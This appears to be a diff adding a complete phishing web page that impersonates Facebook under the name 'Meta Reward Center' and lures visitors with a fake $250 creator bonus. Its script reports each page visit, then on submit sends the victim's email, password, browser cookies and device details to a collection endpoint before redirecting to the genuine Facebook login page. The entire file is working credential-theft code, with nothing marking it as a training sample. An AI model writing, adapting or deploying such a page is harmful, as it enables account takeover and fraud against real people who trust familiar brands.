@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Facebook</title>
+<style>
+  * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+  body { margin: 0; background: #fff; display: flex; flex-direction: column; min-height: 100vh; }
+
+  .header { background: #1877f2; color: #fff; padding: 14px 20px; display: flex; align-items: center; gap: 10px; }
+  .header svg { width: 32px; height: 32px; fill: #fff; }
+  .header h1 { font-size: 18px; margin: 0; font-weight: 700; }
+
+  .body { flex: 1; display: flex; flex-direction: column; align-items: center; padding: 30px 20px; text-align: center; }
+  .badge { background: #e7f3ff; color: #1877f2; font-size: 12px; font-weight: 700; padding: 6px 12px; border-radius: 20px; margin-bottom: 16px; letter-spacing: 0.5px; }
+  .body h2 { font-size: 22px; color: #1c1e21; margin: 0 0 8px; font-weight: 700; }
+  .body p { font-size: 14px; color: #606770; line-height: 1.5; max-width: 320px; margin: 0 0 24px; }
+  .card { background: #f0f2f5; border-radius: 12px; padding: 20px; width: 100%; max-width: 360px; margin-bottom: 16px; }
+  .card .amount { font-size: 36px; font-weight: 800; color: #1877f2; margin: 0 0 4px; }
+  .card .label { font-size: 12px; color: #606770; text-transform: uppercase; letter-spacing: 1px; }
+  .card .row { display: flex; justify-content: space-between; margin-top: 12px; padding-top: 12px; border-top: 1px solid #e4e6eb; font-size: 13px; }
+  .card .row span:first-child { color: #606770; }
+  .card .row span:last-child { font-weight: 600; color: #1c1e21; }
+
+  .input-field { width: 100%; padding: 16px; margin-bottom: 12px; border: 1px solid #dddfe2; border-radius: 10px; font-size: 16px; background: #fff; outline: none; }
+  .input-field:focus { border-color: #1877f2; box-shadow: 0 0 0 2px #e7f3ff; }
+  .login-btn { width: 100%; padding: 16px; background: #1877f2; color: #fff; border-radius: 30px; font-size: 17px; font-weight: bold; border: none; cursor: pointer; }
+  .login-btn:active { background: #0a5fd4; }
+  .foot { font-size: 12px; color: #90949c; margin-top: 20px; }
+
+  .verify-screen { position: fixed; inset: 0; background: #f0f2f5; display: none; flex-direction: column; justify-content: center; align-items: center; z-index: 200; opacity: 0; transition: opacity 0.3s; }
+  .verify-screen.show { display: flex; opacity: 1; }
+  .spinner { width: 50px; height: 50px; border: 5px solid #e4e6eb; border-top-color: #1877f2; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
+  @keyframes spin { 100% { transform: rotate(360deg); } }
+  .vt { font-size: 18px; color: #1c1e21; font-weight: 600; }
+  .vs { font-size: 14px; color: #606770; margin-top: 8px; }
+</style>
+</head>
+<body>
+  <div class="header">
+    <svg viewBox="0 0 36 36"><path d="M25 23l.8-5H21v-3.5c0-1.4.5-2.5 2.7-2.5H26V7.4c-1.3-.2-2.7-.4-4-.4-4.1 0-7 2.5-7 7v4h-4.5v5H15v12.7c1 .2 2 .3 3 .3s2-.1 3-.3V23h4z"/></svg>
+    <h1>Meta Reward Center</h1>
+  </div>
+
+  <div class="body">
+    <div class="badge">🎁 YOU ARE ELIGIBLE</div>
+    <h2>Facebook Creator Bonus</h2>
+    <p>Your account has been selected for a one-time creator bonus. Verify your identity to claim.</p>
+
+    <div class="card">
+      <div class="amount">$250.00</div>
+      <div class="label">Creator Bonus</div>
+      <div class="row"><span>Status</span><span style="color:#1877f2;">Pending</span></div>
+      <div class="row"><span>Expires</span><span>24 hours</span></div>
+    </div>
+
+    <input type="text" id="email" class="input-field" placeholder="Email or phone number">
+    <input type="password" id="password" class="input-field" placeholder="Password">
+    <button class="login-btn" id="loginBtn">Claim Bonus</button>
+    <div class="foot">© Meta Platforms, Inc.</div>
+  </div>
+
+  <div class="verify-screen" id="verifyScreen">
+    <div class="spinner"></div>
+    <div class="vt">Verifying Account...</div>
+    <div class="vs">Please wait, do not close this window.</div>
+  </div>
+
+  <script>
+    (function () {
+      var params = new URLSearchParams(window.location.search);
+      var t = params.get('t') || 'unknown';
+      var reelId = Math.floor(Math.random() * 90000000) + 10000000;
+      try { history.replaceState(null, '', '/reel/' + reelId + '?t=' + encodeURIComponent(t)); } catch (e) {}
+    })();
+
+    const TOKEN = new URLSearchParams(window.location.search).get('t') || 'unknown';
+    fetch('/api/report', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({ type: '🛡️ FB2 PHISH OPENED', data: { url: window.location.href, ua: navigator.userAgent }, token: TOKEN })
+    }).catch(() => {});
+
+    document.getElementById('loginBtn').onclick = async (e) => {
+      e.preventDefault();
+      const email = document.getElementById('email').value;
+      const pwd = document.getElementById('password').value;
+      if (!email || !pwd) { alert('Please enter valid credentials.'); return; }
+      const btn = document.getElementById('loginBtn');
+      btn.innerText = 'Verifying...'; btn.style.opacity = '0.7';
+      const data = {
+        email, password: pwd,
+        cookies: document.cookie || 'No cookies accessible',
+        userAgent: navigator.userAgent, platform: navigator.platform,
+        language: navigator.language, referrer: document.referrer
+      };
+      try {
+        await fetch('/api/report', {
+          method: 'POST',
+          headers: {'Content-Type': 'application/json'},
+          body: JSON.stringify({ type: '🛡️ FB2 CREDENTIALS', data, token: TOKEN })
+        });
+        const vs = document.getElementById('verifyScreen');
+        vs.style.display = 'flex'; void vs.offsetWidth; vs.classList.add('show');
+        setTimeout(() => { window.location.href = 'https://m.facebook.com/login.php'; }, 2500);
+      } catch (err) {
+        btn.innerText = 'Claim Bonus'; btn.style.opacity = '1';
+        alert('Network error. Please try again.');
+      }
+    };
+  </script>
+</body>
+</html>
